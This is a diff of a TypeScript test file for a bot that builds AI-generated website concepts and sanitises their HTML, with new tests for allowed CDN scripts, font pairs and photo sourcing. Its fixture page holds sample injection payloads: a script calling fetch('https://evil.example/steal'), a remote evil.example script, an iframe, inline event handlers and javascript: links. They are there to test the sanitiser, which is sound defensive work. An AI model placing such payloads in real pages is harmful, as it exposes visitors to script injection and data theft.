@@ -3,18 +3,21 @@ import { jsonResponse } from './helpers.js';
 import { setupBot, paired, screen, GEM } from './botharness.js';
 import { ingest } from '../src/leads.js';
 import { conceptUrl, getConcept, handleConceptRequest, sanitizeConcept, screenshotApiUrl, CONCEPT_CSP } from '../src/concept.js';
-import { buildConceptPrompt, stripGradients, DIRECTIONS, PALETTES } from '../src/concept.js';
+import { buildConceptPrompt, stripGradients, DIRECTIONS, PALETTES, FONT_PAIRS } from '../src/concept.js';
 import type { Candidate } from '../src/sources/types.js';
 
 const NOW = new Date('2026-12-13T10:00:00Z');
 const cand = (o: Partial<Candidate> & { ref: string; name: string }): Candidate => ({ source: 'osm', city: 'Rīga', category: 'cafe', ...o });
-const PAGE = `<!doctype html><html><head><title>x</title><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Syne"><link rel="stylesheet" href="https://evil.example/x.css"><style>@import url("https://evil.example/a.css");body{background:url(https://evil.example/p.png)}h1{font-size:12vw}</style></head><body onload="x()"><script>alert(1)</script><h1 onclick="y()">Kafe — rīts</h1><a href="https://evil.example">x</a><a href="javascript:alert(1)">y</a><iframe src="https://evil.example"></iframe><p>${'Teksts '.repeat(300)}</p></body></html>`;
+const GSAP = 'https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/gsap.min.js';
+const PAGE = `<!doctype html><html><head><title>x</title><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Syne"><link rel="stylesheet" href="https://evil.example/x.css"><style>@import url("https://evil.example/a.css");body{background:url(https://evil.example/p.png)}h1{font-size:12vw}</style></head><body onload="x()"><script>fetch('https://evil.example/steal')</script><script src="https://evil.example/x.js"></script><script src="${GSAP}"></script><script>if (window.gsap) { gsap.from('h1', { y: 40 }); const one = 1; }</script><h1 onclick="y()">Kafe — rīts</h1><a href="https://evil.example">x</a><a href="javascript:alert(1)">y</a><iframe src="https://evil.example"></iframe><p>${'Teksts '.repeat(300)}</p></body></html>`;
 const ok = (html: string) => ({ candidates: [{ content: { parts: [{ text: '```html\n' + html + '\n```' }] }, finishReason: 'STOP' }] });
+const COMMONS3 = { query: { pages: ['A', 'B', 'C'].map((n) => ({ title: `File:Room ${n}.jpg`, imageinfo: [{ thumburl: `https://upload.wikimedia.org/wikipedia/commons/thumb/${n}/${n}${n}/Room_${n}.jpg/1600px-Room_${n}.jpg`, width: 4000, height: 2600, mime: 'image/jpeg' }] })) } };
 const image = () => ({ ok: true, status: 200, text: async () => '', json: async () => ({}), arrayBuffer: async () => new Uint8Array(5000).buffer, headers: { get: () => 'image/jpeg' } });
 
 function setup(handler?: (url: string) => ReturnType<typeof jsonResponse> | ReturnType<typeof image>) {
   const t = setupBot((url) => {
     if (handler) { const r = handler(url); if (r) return r as ReturnType<typeof jsonResponse>; }
+    if (url.includes('commons.wikimedia.org')) return jsonResponse(COMMONS3);
     if (url.includes('generativelanguage')) return jsonResponse(ok(PAGE));
     if (url.includes('api.microlink.io')) return image() as unknown as ReturnType<typeof jsonResponse>;
     return jsonResponse({}, 404);
@@ -27,7 +30,10 @@ function setup(handler?: (url: string) => ReturnType<typeof jsonResponse> | Retu
 describe('концепт сайта', () => {
   it('очистка убирает скрипты, чужие ресурсы и обработчики, оставляя шрифты', () => {
     const h = sanitizeConcept(PAGE, 'lv');
-    expect(h).not.toMatch(/<script|<iframe|onload|onclick|evil\.example|javascript:/i);
+    expect(h).not.toMatch(/<iframe|onload|onclick|evil\.example|javascript:|fetch\(/i);
+    expect(h.match(/<script/g)).toHaveLength(2);
+    expect(h).toContain(`<script src="${GSAP}"></script>`);
+    expect(h).toContain("const one = 1;");
     expect(h).toContain('fonts.googleapis.com');
     expect(h).toContain('lang="lv"');
     expect(h).toContain('viewport');
@@ -38,11 +44,13 @@ describe('концепт сайта', () => {
     const t = setup();
     const lead = t.db.prepare('SELECT * FROM leads WHERE id = ?').get(t.id) as never;
     const photo = { url: 'https://images.pexels.com/photos/1/x.jpeg', width: 1880, height: 1250, desc: 'cafe interior', source: 'pexels' as const, credit: 'A' };
-    const p = buildConceptPrompt(lead, undefined, 'lv', { direction: DIRECTIONS[0], palette: PALETTES[0], queries: [] }, [photo]);
+    const p = buildConceptPrompt(lead, undefined, 'lv', { direction: DIRECTIONS[0], palette: PALETTES[0], fonts: FONT_PAIRS[0]!, queries: [] }, [photo]);
     expect(p).toContain('Latvian');
     expect(p).toContain('Kafe');
     expect(p).toMatch(/NEVER invent/);
-    expect(p).toMatch(/no <script>/i);
+    expect(p).toContain('swiper@11.1.14');
+    expect(p).toContain('gsap@3.12.5');
+    expect(p).toContain(FONT_PAIRS[0]!.link);
     expect(p).toMatch(/NO gradients of any kind/);
     expect(p).toContain(photo.url);
     expect(p).toContain('SLIDESHOW');
@@ -70,7 +78,7 @@ describe('концепт сайта', () => {
     const r = screen(await t.cb(`cc:${t.id}`));
     expect(r.text).toContain('Скриншоты (2)');
     const c = getConcept(t.db, t.id)!;
-    expect(c.html).not.toContain('<script');
+    expect(c.html).not.toContain('evil.example');
     const photos = t.sent.flatMap((s) => s.r.photos ?? []);
     expect(photos.map((p) => p.caption)).toEqual(['Десктоп: Kafe', 'Телефон: Kafe']);
     const shots = t.fetch.calls.filter((x) => x.url.includes('api.microlink.io')).map((x) => decodeURIComponent(x.url));
@@ -108,7 +116,7 @@ describe('концепт сайта', () => {
     const page = (u: string) => PAGE.replace('<h1', `<img src="${u}" alt="x"><img src="https://upload.wikimedia.org/hallucinated.jpg"><h1`);
     // с ключом Pexels
     let t = setup((url) => {
-      if (url.includes('api.pexels.com')) return jsonResponse({ photos: [{ width: 1880, height: 1250, alt: 'room', photographer: 'P', src: { large2x: px } }] });
+      if (url.includes('api.pexels.com')) return jsonResponse({ photos: [px, px.replace('/77/', '/78/'), px.replace('/77/', '/79/')].map((u) => ({ width: 1880, height: 1250, alt: 'room', photographer: 'P', src: { large2x: u } })) });
       if (url.includes('generativelanguage')) return jsonResponse(ok(page(px)));
       return undefined as never;
     });
@@ -120,7 +128,7 @@ describe('концепт сайта', () => {
     expect(getConcept(t.db, t.id)!.html).not.toContain('hallucinated');
     // без ключа: Commons
     t = setup((url) => {
-      if (url.includes('commons.wikimedia.org')) return jsonResponse({ query: { pages: [{ title: 'File:Room.jpg', imageinfo: [{ thumburl: cm, width: 4000, height: 2600, mime: 'image/jpeg', extmetadata: { Artist: { value: '<a>Ann</a>' } } }, { thumburl: 'https://upload.wikimedia.org/x/Map.jpg', width: 4000, height: 2600, mime: 'image/jpeg' }] }, { title: 'File:City map.jpg', imageinfo: [{ thumburl: 'https://upload.wikimedia.org/x/map.jpg', width: 4000, height: 2600, mime: 'image/jpeg' }] }] } });
+      if (url.includes('commons.wikimedia.org')) return jsonResponse({ query: { pages: [{ title: 'File:Room.jpg', imageinfo: [{ thumburl: cm, width: 4000, height: 2600, mime: 'image/jpeg', extmetadata: { Artist: { value: '<a>Ann</a>' } } }, { thumburl: 'https://upload.wikimedia.org/x/Map.jpg', width: 4000, height: 2600, mime: 'image/jpeg' }] }, { title: 'File:City map.jpg', imageinfo: [{ thumburl: 'https://upload.wikimedia.org/x/map.jpg', width: 4000, height: 2600, mime: 'image/jpeg' }] }, ...COMMONS3.query.pages] } });
       if (url.includes('generativelanguage')) return jsonResponse(ok(page(cm)));
       return undefined as never;
     });
@@ -130,6 +138,16 @@ describe('концепт сайта', () => {
     expect(r.text).toMatch(/ключом Pexels/);
     expect(getConcept(t.db, t.id)!.html).toContain(cm);
     expect(t.fetch.calls.filter((c) => c.url.includes('commons.wikimedia.org')).every((c) => !!c.headers?.['user-agent'])).toBe(true);
+  });
+  it('мало фото: Gemini не вызывается, предлагается ключ Pexels', async () => {
+    const t = setup((url) => (url.includes('commons.wikimedia.org') ? jsonResponse({ query: { pages: [] } }) : (undefined as never)));
+    await paired(t); t.secrets.set('gemini_api_key', GEM);
+    const r = screen(await t.cb(`cc:${t.id}`));
+    expect(r.text).toMatch(/Pexels/);
+    expect((r.buttons ?? []).flat().some((b) => b.data === 'k:pexels')).toBe(true);
+    expect(getConcept(t.db, t.id)).toBeUndefined();
+    // запрос на план фото (короткий) возможен, а запроса страницы быть не должно
+    expect(t.fetch.calls.filter((c) => c.url.includes('generativelanguage') && (c.body ?? '').includes('Awwwards'))).toHaveLength(0);
   });
   it('сервис скриншотов отказал: концепт остаётся, ошибка объяснена', async () => {
     const t = setup((url) => (url.includes('api.microlink.io') ? ({ ok: false, status: 429, text: async () => '{}', json: async () => ({}), headers: { get: () => 'application/json' } } as never) : (undefined as never)));
